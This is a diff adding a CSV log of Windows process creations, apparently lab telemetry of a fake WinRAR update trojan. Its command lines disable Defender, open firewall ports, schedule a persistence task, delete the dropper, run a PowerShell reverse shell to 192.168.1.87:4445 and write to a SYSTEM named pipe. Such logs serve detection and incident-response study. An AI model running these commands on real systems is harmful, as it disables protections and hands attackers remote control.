@@ -1,0 +1,55 @@
+time,pid,ppid,parent,image,integrity,user,command
+10:42:36.475,8468,1216,msedge.exe,WinRAR_Update_v7.01.exe,Medium,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","""C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe"""
+10:42:40.115,9132,1216,msedge.exe,WinRAR_Update_v7.01.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","""C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe"""
+10:42:40.244,3812,1216,msedge.exe,WinRAR_Update_v7.01.exe,Medium,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","""C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe"""
+10:42:40.404,5740,9132,WinRAR_Update_v7.01.exe,powershell.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command ""Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection "
+10:42:41.141,9624,9132,WinRAR_Update_v7.01.exe,WinRarUpdate.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","""C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe"""
+10:42:41.142,9904,9132,WinRAR_Update_v7.01.exe,cmd.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","cmd.exe /c timeout /t 2 /nobreak >nul & del ""C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe"""
+10:42:41.306,11696,9624,WinRarUpdate.exe,powershell.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command ""Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection "
+10:42:41.308,9900,9624,WinRarUpdate.exe,netsh.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","netsh advfirewall firewall add rule name=""Windows Update Service"" protocol=TCP dir=in localport=4444 action=allow enable=yes profile=any"
+10:42:41.315,2256,9624,WinRarUpdate.exe,netsh.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","netsh advfirewall firewall add rule name=""Windows Update Service"" protocol=TCP dir=out remoteport=4444 action=allow enable=yes profile=any"
+10:42:41.316,8736,9624,WinRarUpdate.exe,netsh.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","netsh advfirewall firewall add rule name=""Windows Telemetry"" protocol=TCP dir=out remoteport=4445 action=allow enable=yes profile=any"
+10:42:41.317,5548,9624,WinRarUpdate.exe,netsh.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","netsh advfirewall firewall add rule name=""WinRAR Application"" program=""C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe"" action=allow dir=in"
+10:42:41.318,9912,9624,WinRarUpdate.exe,schtasks.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","schtasks /create /tn ""WindowsRarUpdate"" /tr ""C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe"" /sc onlogon /rl HIGHEST /f"
+10:42:44.874,9692,1216,msedge.exe,WinRAR_Update_v7.01.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","""C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe"""
+10:42:45.433,1364,9692,WinRAR_Update_v7.01.exe,powershell.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command ""Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection "
+10:42:53.182,4556,9624,WinRarUpdate.exe,winrar-x64-701.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","""C:\Users\Soso\AppData\Local\Temp\winrar-x64-701.exe"""
+10:42:53.182,4680,9692,WinRAR_Update_v7.01.exe,WinRarUpdate.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","""C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe"""
+10:42:53.186,8708,9692,WinRAR_Update_v7.01.exe,cmd.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","cmd.exe /c timeout /t 2 /nobreak >nul & del ""C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe"""
+10:42:53.342,3508,4680,WinRarUpdate.exe,powershell.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command ""Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection "
+10:42:53.347,2216,4680,WinRarUpdate.exe,netsh.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","netsh advfirewall firewall add rule name=""Windows Update Service"" protocol=TCP dir=in localport=4444 action=allow enable=yes profile=any"
+10:42:53.349,3284,4680,WinRarUpdate.exe,netsh.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","netsh advfirewall firewall add rule name=""Windows Update Service"" protocol=TCP dir=out remoteport=4444 action=allow enable=yes profile=any"
+10:42:53.350,2032,4680,WinRarUpdate.exe,netsh.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","netsh advfirewall firewall add rule name=""Windows Telemetry"" protocol=TCP dir=out remoteport=4445 action=allow enable=yes profile=any"
+10:42:53.353,9128,4680,WinRarUpdate.exe,netsh.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","netsh advfirewall firewall add rule name=""WinRAR Application"" program=""C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe"" action=allow dir=in"
+10:42:53.355,8888,4680,WinRarUpdate.exe,schtasks.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","schtasks /create /tn ""WindowsRarUpdate"" /tr ""C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe"" /sc onlogon /rl HIGHEST /f"
+10:42:56.955,10132,4680,WinRarUpdate.exe,winrar-x64-701.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","""C:\Users\Soso\AppData\Local\Temp\winrar-x64-701.exe"""
+10:42:57.910,11272,9624,WinRarUpdate.exe,powershell.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command ""while($true){try{$c=New-Object Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.GetStream()"
+10:43:02.414,9860,4680,WinRarUpdate.exe,powershell.exe,High,"NOT_TRANSLATED
+DESKTOP-S2FPJLL\Soso","powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command ""while($true){try{$c=New-Object Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.GetStream()"
+10:44:29.054,10572,672,services.exe,cmd.exe,System,"NOT_TRANSLATED
+NT AUTHORITY\SYSTEM",cmd.exe /c echo rylubd > \\.\pipe\rylubd
